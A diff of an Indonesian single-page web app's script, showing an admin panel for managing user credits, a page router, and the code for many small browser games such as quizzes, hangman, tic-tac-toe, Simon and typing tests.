+        <div class="stat-card"><div class="stat-value">${users.length}</div><div class="stat-label">Total User</div></div>
+        <div class="stat-card"><div class="stat-value">${users.reduce((s,u) => s + (u.credits || 0), 0)}</div><div class="stat-label">Total Kredit</div></div>
+        <div class="stat-card"><div class="stat-value">${usages.length}</div><div class="stat-label">Total Aksi</div></div>
+        <div class="stat-card"><div class="stat-value">${users.filter(u => u.role === 'admin').length}</div><div class="stat-label">Admin</div></div>
+      </div>
+      <div style="overflow-x:auto;"><table>
+        <thead><tr><th>User</th><th>Role</th><th>Kredit</th><th>Aksi</th><th>Kelola</th></tr></thead>
+        <tbody>
+          ${users.map(u => {
+            const uUsages = usages.filter(x => x.userId === u.id);
+            const spent = uUsages.filter(x => x.cost > 0).reduce((s, x) => s + x.cost, 0);
+            return `
+              <tr>
+                <td><b>${escapeHtml(u.name || 'User')}</b><br/><span class="text-sm text-dim">${escapeHtml(u.email || '')}</span></td>
+                <td>${u.role === 'admin' ? '<span class="badge badge-admin">Admin</span>' : '<span class="badge badge-user">User</span>'}</td>
+                <td><b style="color:var(--accent);">${u.credits ?? 0}</b></td>
+                <td>${uUsages.length} aksi · ${spent} spent</td>
+                <td><div class="flex gap-2 wrap">
+                  <button class="btn btn-sm" onclick="window.__adminAdjust('${u.id}', 10)">+10</button>
+                  <button class="btn btn-sm" onclick="window.__adminAdjust('${u.id}', -10)">-10</button>
+                  <button class="btn btn-sm" onclick="window.__adminSet('${u.id}')">Set</button>
+                </div></td>
+              </tr>`;
+          }).join('')}
+        </tbody>
+      </table></div>`;
+  });
+  activeListeners.push(unsub);
+}
+window.__adminAdjust = async function(uid, delta) {
+  if (userProfile?.role !== 'admin') return toast('Hanya admin', 'error');
+  await adjustCredits(uid, delta);
+  toast('Kredit ' + (delta > 0 ? '+' : '') + delta, 'success');
+};
+window.__adminSet = async function(uid) {
+  if (userProfile?.role !== 'admin') return toast('Hanya admin', 'error');
+  const v = prompt('Set kredit ke berapa?'); if (v === null) return;
+  const n = parseInt(v, 10); if (isNaN(n) || n < 0) return toast('Angka tidak valid', 'error');
+  await setCreditsExact(uid, n);
+  toast('Kredit di-set ke ' + n, 'success');
+};
+
+// ============ RENDER ============
+function render() {
+  if (!currentUser) { renderLogin(); return; }
+  applyTheme(userProfile?.theme || 'default');
+  document.getElementById('app').innerHTML = renderShell();
+  const c = document.getElementById('content');
+  let html = '';
+  if (currentRoute === 'dashboard') html = renderDashboard();
+  else if (currentRoute === 'chat') html = renderChat();
+  else if (currentRoute === 'downloader') html = renderDownloader();
+  else if (currentRoute === 'fun') html = renderFun();
+  else if (currentRoute === 'game') html = renderGame();
+  else if (currentRoute === 'spy') html = renderSpy();
+  else if (currentRoute === 'portfolio') html = renderPortfolio();
+  else if (currentRoute === 'settings') html = renderSettings();
+  else if (currentRoute === 'admin') html = renderAdmin();
+  else html = renderDashboard();
+  c.innerHTML = html;
+  // Post-render hooks
+  if (currentRoute === 'spy') attachSpyListeners();
+  if (currentRoute === 'admin') attachAdminListener();
+  if (currentRoute === 'chat') { const m = document.getElementById('chat-messages'); if (m) setTimeout(() => m.scrollTop = m.scrollHeight, 30); }
+  // Game render hook
+  if (currentRoute === 'game' && currentGame) {
+    setTimeout(() => { if (typeof renderGameHook === 'function') renderGameHook(); }, 10);
+  }
+}
+
+// ============ GAME IMPLEMENTATIONS ============
+let renderGameHook = null;
+// Override renderGameView to call specific game logic
+const origRender = render;
+// Patch: after render, if in game view and currentGame, run game init
+setInterval(() => {
+  if (currentRoute === 'game' && currentGame && gameState.game) {
+    const frame = document.getElementById('game-frame');
+    if (frame && !frame.dataset.inited) {
+      frame.dataset.inited = '1';
+      initGameInto(frame, gameState.game);
+    }
+  } else if (currentRoute !== 'game') {
+    currentGame = null;
+  }
+}, 200);
+
+function initGameInto(el, g) {
+  const kind = g.kind;
+  const skipNote = '<div class="center" style="padding:40px;text-align:center;"><div><div style="font-size:40px;">🚧</div><div class="text-dim mt-1">Game ini dalam pengembangan.</div></div></div>';
+  if (kind === 'skip') { el.innerHTML = skipNote; return; }
+  // Generic quiz engine
+  const quizKinds = ['math','flagquiz','animalquiz','capitalquiz','colorquiz','progquiz','histquiz','sciencequiz','moviequiz','musicquiz','emojiquiz','geoquiz','sportquiz','foodquiz','truefalse','langquiz','spacequiz','hardmath','monthquiz','dayquiz','symbolquiz','instrumentquiz','cityquiz','fruitquiz','vegquiz','objectquiz','rgbquiz','progquiz2','riddle','techquiz','aiquiz','planetquiz','flowerquiz','transportquiz','professionquiz','fastmath','roman','binary','hexquiz','engquiz','synonym','antonym','proverb','animequiz','gamequiz','socialquiz','memequiz','motivquiz','zodiac','catquiz','dogquiz','dinoquiz','bugquiz','fishquiz','birdquiz','treequiz','kitchenquiz','extremequiz','jpquiz','krquiz','arquiz','cnquiz','primequiz','clockquiz','calendarquiz','tempquiz','weightquiz','lengthquiz','volquiz','speedquiz','timequiz','moneyquiz','codequiz','algoquiz','dbquiz','netquiz','mystery','classical'];
+  if (quizKinds.includes(kind)) { initQuizGame(el, g); return; }
+  if (kind === 'guess') { initGuess(el); return; }
+  if (kind === 'rps') { initRPS(el); return; }
+  if (kind === 'hangman') { initHangman(el); return; }
+  if (kind === 'ttt') { initTTT2(el); return; }
+  if (kind === 'simon') { initSimon(el); return; }
+  if (kind === 'reflex') { initReflex(el); return; }
+  if (kind === 'scramble') { initScramble(el); return; }
+  if (kind === 'memory') { initMemory2(el); return; }
+  if (kind === 'dice') { initDice(el); return; }
+  if (kind === 'coin') { initCoin(el); return; }
+  if (kind === 'sequence') { initSequence(el); return; }
+  if (kind === 'oddone') { initOddOne(el); return; }
+  if (kind === 'wordchain') { initWordChain(el); return; }
+  if (kind === 'typing') { initTyping(el); return; }
+  if (kind === 'reactioncolor') { initReactionColor(el); return; }
+  if (kind === 'aim') { initAim(el); return; }
+  if (kind === 'clickspeed') { initClickSpeed(el); return; }
+  if (kind === 'soundquiz') { el.innerHTML = skipNote; return; }
+  el.innerHTML = skipNote;
+}
+
+// --- Simple quiz ---
+function initQuizGame(el, g) {
+  const banks = {
+    math: [['2+2','4','5','3','6'], ['5*3','15','12','8','20'], ['10/2','5','20','2','8'], ['7+8','15','14','16','13']],
+    flagquiz: [['🇮🇩 Bendera negara?','Indonesia','Malaysia','Thailand','Filipina'], ['🇯🇵 Bendera negara?','Jepang','Korea','China','Vietnam']],
+    animalquiz: [['Hewan tercepat di darat?','Cheetah','Singa','Kuda','Rusa'], ['Hewan terbesar di bumi?','Paus biru','Gajah','Hiu','Paus sperma']],
+    capitalquiz: [['Ibukota Indonesia?','Jakarta','Bandung','Surabaya','Medan'], ['Ibukota Jepang?','Tokyo','Osaka','Kyoto','Nagoya']],
+    colorquiz: [['Campuran merah + biru?','Ungu','Hijau','Kuning','Oranye']],
+    progquiz: [['Bahasa untuk web?','JavaScript','Python','C++','Rust'], ['Framework Python?','Django','Laravel','React','Angular']],
+    histquiz: [['Indonesia merdeka tahun?','1945','1940','1950','1930']],
+    sciencequiz: [['Air membeku di suhu?','0°C','100°C','-10°C','50°C']],
+    truefalse: [['Matahari adalah bintang?','Ya','Tidak','',''], ['Bumi datar?','Tidak','Ya','','']]
+  };
+  const bank = banks[g.kind] || banks.math;
+  let score = 0, idx = 0;
+  function next() {
+    if (idx >= bank.length) {
+      el.innerHTML = `<div class="center" style="padding:40px;text-align:center;"><div><div style="font-size:32px;">🏆</div><div style="font-weight:700;font-size:20px;margin:10px 0;">Skor: ${score}/${bank.length}</div><button class="btn btn-solid" onclick="location.reload()">Main Lagi</button></div></div>`;
+      return;
+    }
+    const [q, correct, ...wrong] = bank[idx];
+    const options = [correct, ...wrong].filter(Boolean).slice(0,4).sort(() => Math.random() - 0.5);
+    el.innerHTML = `
+      <div style="max-width:500px;margin:0 auto;">
+        <div class="text-dim text-sm mb-2" style="margin-bottom:12px;">Soal ${idx+1}/${bank.length} · Skor: ${score}</div>
+        <div style="font-size:20px;font-weight:700;margin-bottom:20px;">${escapeHtml(q)}</div>
+        <div style="display:flex;flex-direction:column;gap:10px;">
+          ${options.map(o => `<button class="btn" style="justify-content:flex-start;" onclick="window.__quizAnswer('${escapeAttr(o)}','${escapeAttr(correct)}')">${escapeHtml(o)}</button>`).join('')}
+        </div>
+      </div>`;
+    window.__quizAnswer = (ans, corr) => {
+      if (ans === corr) score++;
+      idx++;
+      next();
+    };
+  }
+  next();
+}
+
+// --- Guess number ---
+function initGuess(el) {
+  let secret = 1 + Math.floor(Math.random() * 100);
+  let tries = 0;
+  el.innerHTML = `<div style="max-width:400px;margin:0 auto;text-align:center;">
+    <div style="font-size:18px;font-weight:700;margin-bottom:12px;">Tebak angka 1-100</div>
+    <input id="guess-input" type="number" placeholder="1-100" />
+    <button class="btn btn-solid mt-2" onclick="window.__guessSubmit()">Tebak</button>
+    <div id="guess-hint" class="mt-2 text-sm text-dim">Belum ada tebakan.</div>
+  </div>`;
+  window.__guessSubmit = () => {
+    const v = parseInt(document.getElementById('guess-input').value, 10);
+    const hint = document.getElementById('guess-hint');
+    if (isNaN(v)) return;
+    tries++;
+    if (v === secret) { hint.innerHTML = `🎉 Benar! ${secret} dalam ${tries} tebakan. <button class="btn btn-sm" onclick="location.reload()">Main Lagi</button>`; }
+    else hint.innerHTML = `Coba lagi. ${v < secret ? 'Terlalu kecil ⬆️' : 'Terlalu besar ⬇️'} (${tries} tebakan)`;
+  };
+}
+
+// --- RPS ---
+function initRPS(el) {
+  let score = { w: 0, l: 0, d: 0 };
+  el.innerHTML = `<div style="text-align:center;"><div style="font-size:20px;font-weight:700;">Batu · Gunting · Kertas</div>
+    <div class="mt-2">Skor: <span id="rps-score">W0 L0 D0</span></div>
+    <div class="flex gap-2 mt-3" style="justify-content:center;">
+      <button class="btn" onclick="window.__rps('batu')">✊ Batu</button>
+      <button class="btn" onclick="window.__rps('gunting')">✌️ Gunting</button>
+      <button class="btn" onclick="window.__rps('kertas')">✋ Kertas</button>
+    </div>
+    <div id="rps-result" class="mt-2" style="font-size:18px;"></div>
+  </div>`;
+  window.__rps = (p) => {
+    const c = ['batu','gunting','kertas'][Math.floor(Math.random() * 3)];
+    let r = '';
+    if (p === c) { score.d++; r = `🤝 Seri! (${p} vs ${c})`; }
+    else if ((p === 'batu' && c === 'gunting') || (p === 'gunting' && c === 'kertas') || (p === 'kertas' && c === 'batu')) { score.w++; r = `🏆 Menang! (${p} vs ${c})`; }
+    else { score.l++; r = `💀 Kalah! (${p} vs ${c})`; }
+    document.getElementById('rps-score').textContent = `W${score.w} L${score.l} D${score.d}`;
+    document.getElementById('rps-result').textContent = r;
+  };
+}
+
+// --- Hangman ---
+function initHangman(el) {
+  const words = ['PROGRAMMER', 'JAVASCRIPT', 'PYTHON', 'KEYBOARD', 'FIREBASE', 'DATABASE', 'NETWORK', 'ALGORITHM'];
+  const word = words[Math.floor(Math.random() * words.length)];
+  let guessed = new Set();
+  const draw = () => {
+    const display = word.split('').map(c => guessed.has(c) ? c : '_').join(' ');
+    el.innerHTML = `<div style="text-align:center;">
+      <div style="font-family:var(--mono);font-size:24px;letter-spacing:4px;margin-bottom:16px;">${display}</div>
+      <div class="text-sm text-dim">Salah: ${[...guessed].filter(c => !word.includes(c)).length}/6</div>
+      <div class="flex gap-1 wrap mt-2" style="justify-content:center;max-width:400px;margin:12px auto 0;">
+        ${'ABCDEFGHIJKLMNOPQRSTUVWXYZ'.split('').map(c => `<button class="btn btn-sm" ${guessed.has(c) ? 'disabled' : ''} onclick="window.__hangmanGuess('${c}')" style="padding:4px 8px;">${c}</button>`).join('')}
+      </div>
+    </div>`;
+  };
+  window.__hangmanGuess = (c) => {
+    guessed.add(c);
+    const wrong = [...guessed].filter(x => !word.includes(x)).length;
+    if (wrong >= 6) { el.innerHTML = `<div class="center" style="padding:40px;text-align:center;"><div><div style="font-size:32px;">💀</div><div style="font-weight:700;">Kalah! Kata: ${word}</div><button class="btn btn-solid mt-2" onclick="location.reload()">Main Lagi</button></div></div>`; return; }
+    if (word.split('').every(c => guessed.has(c))) { el.innerHTML = `<div class="center" style="padding:40px;text-align:center;"><div><div style="font-size:32px;">🏆</div><div style="font-weight:700;">Menang! Kata: ${word}</div><button class="btn btn-solid mt-2" onclick="location.reload()">Main Lagi</button></div></div>`; return; }
+    draw();
+  };
+  draw();
+}
+
+// --- TTT ---
+function initTTT2(el) {
+  let board = Array(9).fill(''); let turn = 'X'; let over = false;
+  const lines = [[0,1,2],[3,4,5],[6,7,8],[0,3,6],[1,4,7],[2,5,8],[0,4,8],[2,4,6]];
+  const checkWin = () => { for (const [a,b,c] of lines) if (board[a] && board[a] === board[b] && board[b] === board[c]) return board[a]; return null; };
+  const draw = () => {
+    const w = checkWin();
+    el.innerHTML = `<div style="text-align:center;">
+      <div style="margin-bottom:12px;font-size:16px;">${over ? (w ? `🏆 ${w} menang!` : '🤝 Seri') : `Giliran: <b style="color:var(--accent);">${turn}</b>`}</div>
+      <div style="display:grid;grid-template-columns:repeat(3,1fr);gap:8px;max-width:320px;margin:0 auto;">
+        ${board.map((v,i) => `<div style="aspect-ratio:1;display:flex;align-items:center;justify-content:center;font-size:36px;font-weight:700;background:var(--panel);border:2px solid var(--border);border-radius:12px;cursor:pointer;" onclick="window.__ttt2Click(${i})">${v}</div>`).join('')}
+      </div>
+      <button class="btn btn-sm mt-3" onclick="location.reload()">Reset</button>
+    </div>`;
+  };
+  window.__ttt2Click = (i) => {
+    if (over || board[i]) return;
+    board[i] = turn;
+    const w = checkWin();
+    if (w) { over = true; draw(); return; }
+    if (board.every(v => v)) { over = true; draw(); return; }
+    turn = turn === 'X' ? 'O' : 'X';
+    // AI
+    if (turn === 'O') {
+      setTimeout(() => {
+        const empty = board.map((v,i) => v ? null : i).filter(i => i !== null);
+        if (empty.length === 0) return;
+        // Try win, block, else random
+        const tryMove = (mark) => { for (const [a,b,c] of lines) { const vs = [board[a],board[b],board[c]]; if (vs.filter(v => v === mark).length === 2 && vs.filter(v => !v).length === 1) return board[a] ? (board[b] ? c : b) : a; } return -1; };
+        let mv = tryMove('O'); if (mv === -1) mv = tryMove('X');
+        if (mv === -1 && !board[4]) mv = 4;
+        if (mv === -1) mv = empty[Math.floor(Math.random() * empty.length)];
+        board[mv] = 'O';
+        const w2 = checkWin();
+        if (w2) { over = true; draw(); return; }
+        if (board.every(v => v)) { over = true; draw(); return; }
+        turn = 'X'; draw();
+      }, 300);
+    }
+    draw();
+  };
+  draw();
+}
+
+// --- Simon ---
+function initSimon(el) {
+  const colors = ['#ff5c5c', '#5cff5c', '#5c5cff', '#ffd05c'];
+  let seq = [], userSeq = [], playing = false, score = 0;
+  const playSeq = async () => {
+    playing = true;
+    for (const c of seq) {
+      const btn = document.getElementById('simon-' + c);
+      if (btn) { btn.style.opacity = '1'; await new Promise(r => setTimeout(r, 400)); btn.style.opacity = '0.5'; await new Promise(r => setTimeout(r, 200)); }
+    }
+    playing = false; userSeq = [];
+  };
+  const draw = () => {
+    el.innerHTML = `<div style="text-align:center;">
+      <div class="text-dim text-sm" style="margin-bottom:8px;">Skor: ${score} · Urutan: ${seq.length}</div>
+      <div style="display:grid;grid-template-columns:repeat(2,1fr);gap:8px;max-width:280px;margin:0 auto;">
+        ${colors.map((c,i) => `<button id="simon-${i}" onclick="window.__simonClick(${i})" style="height:100px;border-radius:12px;border:2px solid var(--border);background:${c};opacity:0.5;cursor:pointer;transition:opacity 0.2s;"></button>`).join('')}
+      </div>
+      <button class="btn btn-solid mt-3" onclick="window.__simonStart()">▶ Mulai</button>
+    </div>`;
+  };
+  window.__simonStart = () => { seq = []; score = 0; nextRound(); };
+  const nextRound = () => { seq.push(Math.floor(Math.random() * 4)); draw(); setTimeout(playSeq, 500); };
+  window.__simonClick = (i) => {
+    if (playing) return;
+    userSeq.push(i);
+    const idx = userSeq.length - 1;
+    if (seq[idx] !== i) { el.innerHTML = `<div class="center" style="padding:40px;text-align:center;"><div><div style="font-size:32px;">💀</div><div style="font-weight:700;">Skor: ${score}</div><button class="btn btn-solid mt-2" onclick="location.reload()">Main Lagi</button></div></div>`; return; }
+    if (userSeq.length === seq.length) { score++; nextRound(); }
+  };
+  draw();
+}
+
+// --- Reflex ---
+function initReflex(el) {
+  el.innerHTML = `<div style="text-align:center;padding:40px;"><div style="font-size:20px;font-weight:700;">Refleks Test</div><p class="text-dim text-sm mt-1">Klik saat layar berubah hijau.</p><button class="btn btn-solid mt-3" onclick="window.__reflexStart()">Mulai</button><div id="reflex-area" class="mt-2"></div></div>`;
+  window.__reflexStart = () => {
+    const area = document.getElementById('reflex-area');
+    area.innerHTML = '<div style="height:200px;background:var(--panel);border:2px solid var(--border);border-radius:12px;display:flex;align-items:center;justify-content:center;">Tunggu...</div>';
+    const delay = 1000 + Math.random() * 3000;
+    setTimeout(() => {
+      const start = Date.now();
+      area.innerHTML = '<div id="reflex-btn" style="height:200px;background:#22f5c8;border-radius:12px;display:flex;align-items:center;justify-content:center;cursor:pointer;color:#04120e;font-weight:700;font-size:20px;">KLIK!</div>';
+      document.getElementById('reflex-btn').onclick = () => {
+        const time = Date.now() - start;
+        area.innerHTML = `<div style="height:200px;background:var(--panel);border-radius:12px;display:flex;flex-direction:column;align-items:center;justify-content:center;"><div style="font-size:32px;font-weight:700;color:var(--accent);">${time} ms</div><div class="text-dim text-sm">${time < 200 ? 'Luar biasa! 🔥' : time < 300 ? 'Cepat! 👍' : 'Coba lagi 💪'}</div><button class="btn btn-solid mt-2" onclick="window.__reflexStart()">Coba Lagi</button></div>`;
+      };
+    }, delay);
+  };
+}
+
+// --- Scramble ---
+function initScramble(el) {
+  const words = ['JAVASCRIPT', 'PYTHON', 'FIREBASE', 'PROGRAMMER', 'DATABASE', 'NETWORK'];
+  const word = words[Math.floor(Math.random() * words.length)];
+  const scrambled = word.split('').sort(() => Math.random() - 0.5).join('');
+  el.innerHTML = `<div style="text-align:center;">
+    <div style="font-size:24px;font-weight:700;letter-spacing:4px;margin-bottom:16px;">${scrambled}</div>
+    <input id="scramble-input" type="text" placeholder="Tebak kata..." style="max-width:300px;margin:0 auto;" />
+    <button class="btn btn-solid mt-2" onclick="window.__scrambleCheck('${word}')">Cek</button>
+    <div id="scramble-result" class="mt-2 text-sm text-dim"></div>
+  </div>`;
+  window.__scrambleCheck = (corr) => {
+    const v = document.getElementById('scramble-input').value.trim().toUpperCase();
+    document.getElementById('scramble-result').innerHTML = v === corr ? '🎉 Benar!' : 'Salah, coba lagi.';
+  };
+}
+
+// --- Memory ---
+function initMemory2(el) {
+  const icons = ['🍎','🍌','🍇','🍓','🍊','🍋','🥝','🍒'];
+  const deck = [...icons, ...icons].sort(() => Math.random() - 0.5).map((icon, i) => ({ id: i, icon, flipped: false, matched: false }));
+  let flipped = [], matched = 0, moves = 0;
+  const draw = () => {
+    el.innerHTML = `<div style="text-align:center;">
+      <div class="text-dim text-sm" style="margin-bottom:12px;">Moves: ${moves} · Matched: ${matched}/8</div>
+      <div style="display:grid;grid-template-columns:repeat(4,1fr);gap:8px;max-width:380px;margin:0 auto;">
+        ${deck.map((c,i) => `<div onclick="window.__memClick(${i})" style="aspect-ratio:1;display:flex;align-items:center;justify-content:center;font-size:26px;background:${c.matched ? 'var(--panel2)' : c.flipped ? 'var(--accent)' : 'var(--panel)'};border:2px solid var(--border);border-radius:12px;cursor:${c.matched ? 'default' : 'pointer'};opacity:${c.matched ? '0.4' : '1'};">${c.flipped || c.matched ? c.icon : '?'}</div>`).join('')}
+      </div>
+    </div>`;
+  };
+  window.__memClick = (i) => {
+    const c = deck[i]; if (c.matched || c.flipped || flipped.length >= 2) return;
+    c.flipped = true; flipped.push(i); draw();
+    if (flipped.length === 2) {
+      moves++;
+      const [a, b] = flipped;
+      if (deck[a].icon === deck[b].icon) { deck[a].matched = deck[b].matched = true; matched++; flipped = []; draw(); }
+      else { setTimeout(() => { deck[a].flipped = deck[b].flipped = false; flipped = []; draw(); }, 700); }
+    }
+  };
+  draw();
+}
+
+// --- Dice ---
+function initDice(el) {
+  el.innerHTML = `<div style="text-align:center;"><div style="font-size:60px;" id="dice-view">🎲</div><button class="btn btn-solid mt-3" onclick="window.__rollDice()">Lempar</button></div>`;
+  window.__rollDice = () => { const v = 1 + Math.floor(Math.random() * 6); const faces = ['⚀','⚁','⚂','⚃','⚄','⚅']; document.getElementById('dice-view').textContent = faces[v-1] + ' ' + v; };
+}
+
+// --- Coin ---
+function initCoin(el) {
+  el.innerHTML = `<div style="text-align:center;"><div style="font-size:60px;" id="coin-view">🪙</div><button class="btn btn-solid mt-3" onclick="window.__flipCoin()">Lempar Koin</button></div>`;
+  window.__flipCoin = () => { const r = Math.random() < 0.5 ? 'KEPALA' : 'EKOR'; document.getElementById('coin-view').textContent = r === 'KEPALA' ? '🪙 KEPALA' : '🪙 EKOR'; };
+}
+
+// --- Sequence ---
+function initSequence(el) {
+  const start = 2 + Math.floor(Math.random() * 5);
+  const mult = 2 + Math.floor(Math.random() * 3);
+  const seq = [start, start * mult, start * mult * mult, start * mult * mult * mult];
+  el.innerHTML = `<div style="text-align:center;"><div style="font-size:20px;font-weight:700;margin-bottom:12px;">${seq.slice(0,3).join(', ')}, ?</div><input id="seq-input" type="number" placeholder="Angka berikutnya" style="max-width:300px;margin:0 auto;" /><button class="btn btn-solid mt-2" onclick="window.__seqCheck(${seq[3]})">Cek</button><div id="seq-result" class="mt-2"></div></div>`;
+  window.__seqCheck = (corr) => { const v = parseInt(document.getElementById('seq-input').value, 10); document.getElementById('seq-result').innerHTML = v === corr ? '🎉 Benar!' : `Salah. Jawaban: ${corr}`; };
+}
+
+// --- Odd one out ---
+function initOddOne(el) {
+  const sets = [['🍎','🍌','🍇','🚗'], ['🐶','🐱','🐭','🚀'], ['⚽','🏀','🎾','📱']];
+  const s = sets[Math.floor(Math.random() * sets.length)];
+  const idx = Math.floor(Math.random() * 4);
+  el.innerHTML = `<div style="text-align:center;"><div style="font-size:20px;font-weight:700;margin-bottom:12px;">Mana yang berbeda?</div><div class="flex gap-2 wrap" style="justify-content:center;">${s.map((x,i) => `<button class="btn" style="font-size:32px;" onclick="window.__oddCheck(${i === 3 ? 1 : 0})">${x}</button>`).join('')}</div><div id="odd-result" class="mt-2"></div></div>`;
+  window.__oddCheck = (correct) => { document.getElementById('odd-result').innerHTML = correct ? '🎉 Benar!' : 'Salah!'; };
+}
+
+// --- Word chain ---
+function initWordChain(el) {
+  el.innerHTML = `<div style="text-align:center;"><div style="font-size:20px;font-weight:700;margin-bottom:12px;">Ketik kata yang dimulai dengan huruf terakhir</div><div id="wc-last" style="font-size:32px;color:var(--accent);margin:12px 0;">A</div><input id="wc-input" type="text" placeholder="Kata dimulai dengan huruf di atas" style="max-width:300px;margin:0 auto;" /><button class="btn btn-solid mt-2" onclick="window.__wcSubmit()">Kirim</button><div id="wc-result" class="mt-2 text-dim"></div></div>`;
+  window.__wcSubmit = () => {
+    const v = document.getElementById('wc-input').value.trim().toLowerCase();
+    const last = document.getElementById('wc-last').textContent.toLowerCase();
+    if (!v) return;
+    if (v[0] === last) { document.getElementById('wc-last').textContent = v[v.length - 1].toUpperCase(); document.getElementById('wc-result').innerHTML = '✅ Ok! Next: ' + v[v.length-1].toUpperCase(); document.getElementById('wc-input').value = ''; }
+    else document.getElementById('wc-result').innerHTML = '❌ Harus mulai dengan ' + last.toUpperCase();
+  };
+}
+
+// --- Typing speed ---
+function initTyping(el) {
+  const texts = ['the quick brown fox jumps over the lazy dog', 'programming is fun and creative', 'firebase makes realtime easy'];
+  const text = texts[Math.floor(Math.random() * texts.length)];
+  let start = null;
+  el.innerHTML = `<div style="text-align:center;"><div style="font-size:16px;font-family:var(--mono);margin-bottom:12px;padding:12px;background:var(--panel);border-radius:12px;">${text}</div><textarea id="typ-input" placeholder="Ketik di sini..." style="max-width:400px;margin:0 auto;"></textarea><div id="typ-result" class="mt-2 text-dim"></div></div>`;
+  document.getElementById('typ-input').addEventListener('input', () => {
+    if (!start) start = Date.now();
+    const v = document.getElementById('typ-input').value;
+    if (v === text) {
+      const sec = (Date.now() - start) / 1000;
+      const wpm = Math.round((text.split(' ').length / sec) * 60);
+      document.getElementById('typ-result').innerHTML = `🎉 ${sec.toFixed(1)}s · ${wpm} WPM`;
+    }
+  });
+}
+
+// --- Reaction color ---
+function initReactionColor(el) {
+  const colors = ['red', 'green', 'blue', 'yellow', 'purple', 'orange'];
+  const names = ['MERAH', 'HIJAU', 'BIRU', 'KUNING', 'UNGU', 'ORANYE'];
+  let score = 0, timeLeft = 30;
+  const nextRound = () => {
+    const wordIdx = Math.floor(Math.random() * names.length);
+    const colorIdx = Math.floor(Math.random() * colors.length);
+    el.innerHTML = `<div style="text-align:center;">
+      <div class="text-dim text-sm">Skor: ${score} · Waktu: ${timeLeft}s</div>
+      <div style="font-size:40px;font-weight:700;color:${colors[colorIdx]};margin:24px 0;">${names[wordIdx]}</div>
+      <div class="flex gap-2 wrap" style="justify-content:center;">
+        ${colors.map((c,i) => `<button class="btn" onclick="window.__rcClick(${i},${colorIdx})">${names[i]}</button>`).join('')}
+      </div>
+    </div>`;
+    window.__rcClick = (i, corr) => { if (i === corr) score++; nextRound(); };
+  };
+  const timer = setInterval(() => { timeLeft--; if (timeLeft <= 0) { clearInterval(timer); el.innerHTML = `<div class="center" style="padding:40px;text-align:center;"><div><div style="font-size:32px;font-weight:700;">Skor: ${score}</div><button class="btn btn-solid mt-2" onclick="location.reload()">Main Lagi</button></div></div>`; } else if (el.querySelector('div')) { const t = el.querySelector('.text-dim.text-sm'); if (t) t.textContent = `Skor: ${score} · Waktu: ${timeLeft}s`; } }, 1000);
+  nextRound();
+}
+
+// --- Aim trainer ---
+function initAim(el) {
+  let score = 0, timeLeft = 30;
+  const draw = () => {
+    el.innerHTML = `<div style="text-align:center;"><div class="text-dim text-sm" style="margin-bottom:8px;">Skor: ${score} · Waktu: ${timeLeft}s</div><div id="aim-area" style="position:relative;height:340px;background:var(--panel);border-radius:12px;overflow:hidden;cursor:crosshair;"></div></div>`;
+    spawn();
+  };
+  const spawn = () => {
+    const area = document.getElementById('aim-area'); if (!area) return;
+    area.innerHTML = '';
+    const x = 30 + Math.random() * 280; const y = 30 + Math.random() * 240;
+    const t = document.createElement('div');
+    t.style.cssText = `position:absolute;left:${x}px;top:${y}px;width:40px;height:40px;background:var(--hot);border-radius:50%;cursor:pointer;`;
+    t.onclick = () => { score++; spawn(); };
+    area.appendChild(t);
+  };
+  draw();
+  const timer = setInterval(() => { timeLeft--; if (timeLeft <= 0) { clearInterval(timer); el.innerHTML = `<div class="center" style="padding:40px;text-align:center;"><div><div style="font-size:32px;font-weight:700;">Skor: ${score}</div><button class="btn btn-solid mt-2" onclick="location.reload()">Main Lagi</button></div></div>`; } else { const s = el.querySelector('.text-dim.text-sm'); if (s) s.textContent = `Skor: ${score} · Waktu: ${timeLeft}s`; } }, 1000);
+}
+
+// --- Click speed ---
+function initClickSpeed(el) {
+  let count = 0, timeLeft = 10, started = false;
+  el.innerHTML = `<div style="text-align:center;"><div style="font-size:32px;font-weight:700;color:var(--accent);" id="cs-count">0</div><div class="text-dim text-sm">Klik dalam 10 detik</div><button class="btn btn-solid mt-3" id="cs-btn">KLIK!</button></div>`;
+  document.getElementById('cs-btn').onclick = () => {
+    if (!started) { started = true; const timer = setInterval(() => { timeLeft--; if (timeLeft <= 0) { clearInterval(timer); document.getElementById('cs-btn').disabled = true; document.getElementById('cs-btn').textContent = `Selesai! ${count} CPS`; } }, 1000); }
+    count++; document.getElementById('cs-count').textContent = count;
+  };
+}
+
+// ============ END GAME IMPL ============
+
+// ============ BOOT ============
+// (bootApp / renderSpyView defined above before this block, run on load)
+</script>
+</body>
+</html>
